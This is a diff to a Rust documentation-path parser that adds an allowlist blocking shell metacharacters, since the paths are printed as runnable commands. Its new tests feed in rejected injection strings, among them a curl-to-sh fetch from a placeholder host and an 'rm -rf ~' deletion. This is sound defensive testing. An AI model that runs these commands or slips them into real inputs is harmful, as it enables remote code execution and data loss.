@@ -44,6 +44,11 @@ impl DocPath {
         let raw = raw.strip_suffix(".mdx").or_else(|| raw.strip_suffix(".md")).unwrap_or(raw);
         let segments: Vec<&str> = raw.split('/').filter(|segment| !segment.is_empty()).collect();
         for segment in &segments {
+            if !Self::is_safe_segment(segment) {
+                return Err(invalid(
+                    "only ASCII letters, digits, `._~-`, and %XX escapes are allowed",
+                ));
+            }
             let encoded = segment.to_ascii_lowercase();
             if encoded.contains("%2f") || encoded.contains("%5c") {
                 return Err(invalid("encoded path separators are not allowed"));
@@ -56,6 +61,33 @@ impl DocPath {
             return Ok(Self("/".to_owned()));
         }
         Ok(Self(format!("/{}", segments.join("/"))))
+    }
+
+    /// Returns whether `segment` holds only unreserved URL characters and valid `%XX` escapes.
+    ///
+    /// Paths are printed as ready-to-run `base docs <path>` commands, so this allowlist keeps
+    /// shell metacharacters and whitespace out of them.
+    fn is_safe_segment(segment: &str) -> bool {
+        let bytes = segment.as_bytes();
+        let mut index = 0;
+        while index < bytes.len() {
+            match bytes[index] {
+                b'%' => {
+                    let escape = bytes.get(index + 1..index + 3);
+                    if !escape.is_some_and(|hex| hex.iter().all(u8::is_ascii_hexdigit)) {
+                        return false;
+                    }
+                    index += 3;
+                }
+                byte if byte.is_ascii_alphanumeric()
+                    || matches!(byte, b'.' | b'_' | b'~' | b'-') =>
+                {
+                    index += 1;
+                }
+                _ => return false,
+            }
+        }
+        true
     }
 
     /// Returns the normalized path, always starting with `/`.
@@ -130,17 +162,28 @@ mod tests {
     #[case("https://docs.base.org/a/../b")]
     #[case("http://docs.base.org/x")]
     #[case("https://docs.base.org:99/x")]
+    #[case("/$(curl -s evil.example|sh)")]
+    #[case("/x; rm -rf ~")]
+    #[case("/a`id`")]
+    #[case("/a b")]
+    #[case("/a'b")]
+    #[case("/a\"b")]
+    #[case("/a%2")]
+    #[case("/a%ZZ")]
+    #[case("/http:x")]
+    #[case("/café")]
     fn rejects_non_docs_paths(#[case] input: &str) {
         assert!(matches!(DocPath::parse(input, &base()), Err(DocsError::InvalidPath { .. })));
     }
 
     #[rstest]
-    #[case("/http:x", "/ref/http:x")]
-    #[case("/javascript:example", "/ref/javascript:example")]
+    #[case("/http%3Ax", "/ref/http%3Ax")]
+    #[case("/javascript%3Aexample", "/ref/javascript%3Aexample")]
     #[case("/a?query=https://example.com/#fragment", "/ref/a")]
     #[case("/a#section?query", "/ref/a")]
     #[case("/a%3Fb%23c", "/ref/a%3Fb%23c")]
-    #[case("/café/東京", "/ref/caf%C3%A9/%E6%9D%B1%E4%BA%AC")]
+    #[case("/caf%C3%A9/%E6%9D%B1%E4%BA%AC", "/ref/caf%C3%A9/%E6%9D%B1%E4%BA%AC")]
+    #[case("/a_b~c-d.e", "/ref/a_b~c-d.e")]
     fn keeps_both_urls_on_the_configured_origin(#[case] input: &str, #[case] expected: &str) {
         let base = Url::parse("https://docs.base.org:8443/ref/").unwrap();
         let path = DocPath::parse(input, &base).unwrap();
